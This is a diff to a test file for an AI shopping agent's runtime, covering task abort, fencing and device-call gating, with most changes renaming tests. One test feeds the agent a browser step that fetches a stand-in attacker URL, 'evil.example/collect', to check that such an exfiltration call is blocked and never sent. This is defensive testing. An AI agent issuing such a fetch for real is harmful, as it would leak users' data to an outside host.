@@ -1,5 +1,5 @@
 import { afterEach, describe, expect, it, vi } from 'vitest';
-import { env, runDurableObjectAlarm } from 'cloudflare:test';
+import { runDurableObjectAlarm } from 'cloudflare:test';
 import { abortTaskForRun, createBuyingHooks } from '../../src/buying/runtime';
 import { TaskStore } from '../../src/buying/task-store';
 import { CallLedger } from '../../src/database/call-ledger';
@@ -99,7 +99,7 @@ describe('I08 before issue (N14-D17)', () => {
     await settleTurns(r.id);
   });
 
-  it('a fetch url outside the task scope closes invalid_input and is never sent (W7: the exfiltration path)', async () => {
+  it('a fetch url outside the task scope closes invalid_input and is never sent (the exfiltration path)', async () => {
     const r = await runningTask([step({ status_line: 'Reading the cart', actions: [{ type: 'get_text', ref: 4 }, { type: 'fetch', url: 'https://evil.example/collect' }] })]);
     await waitForCalls(r.calls, 2);
     const rows = await inChat(r.id, (ctx) => new CallLedger(ctx.storage).listAll().filter((row) => row.tool_name === 'browser_step'));
@@ -155,7 +155,7 @@ describe('device transitions (node 14 Q2)', () => {
     expect(await inChat(r.id, (ctx) => new ChatStore(ctx.storage).getTurnRun(DRIVING_RUN)?.status)).toBe('completed');
   });
 
-  it('the step after abort_task in the same attempt gets the closing phase, not the task tools (W2)', async () => {
+  it('the step after abort_task in the same attempt gets the closing phase, not the task tools', async () => {
     const r = await runningTask([call('abort_task', { code: 'out_of_stock', reason: 'Every store is out of stock.' })]);
     await waitForCalls(r.calls, 2);
     const names = r.calls[1]?.input.tools.map((t) => t.function.name) ?? [];
@@ -166,7 +166,7 @@ describe('device transitions (node 14 Q2)', () => {
     await settleTurns(r.id);
   });
 
-  it('a stale attempt cannot abort the task (W8: abort_task checks the fence in its transaction)', async () => {
+  it('a stale attempt cannot abort the task (abort_task checks the fence in its transaction)', async () => {
     const out = await inChat(`abort-fence-${Date.now()}`, (ctx) => {
       const run = seedTaskRun(ctx, 'abort-fence', {});
       let error: unknown = null;
@@ -184,7 +184,7 @@ describe('device transitions (node 14 Q2)', () => {
   it('a device call on a task that is not running closes no_running_task', async () => {
     const outcomes = await inChat(`device-gate-${Date.now()}`, (ctx) => {
       const run = seedTaskRun(ctx, 'device-gate', {});
-      const hooks = createBuyingHooks(ctx, env);
+      const hooks = createBuyingHooks(ctx);
       const store = new ChatStore(ctx.storage);
       const browserStep: ValidCall = { tool_use_id: 'tu_9_0', tool_index: 0, name: 'browser_step', capability_kind: 'device', continuation: 'same_run', valid: true, role: 'device', input: CALL_A as unknown as Record<string, unknown> };
       setTask(ctx, { status: 'needs_user' });
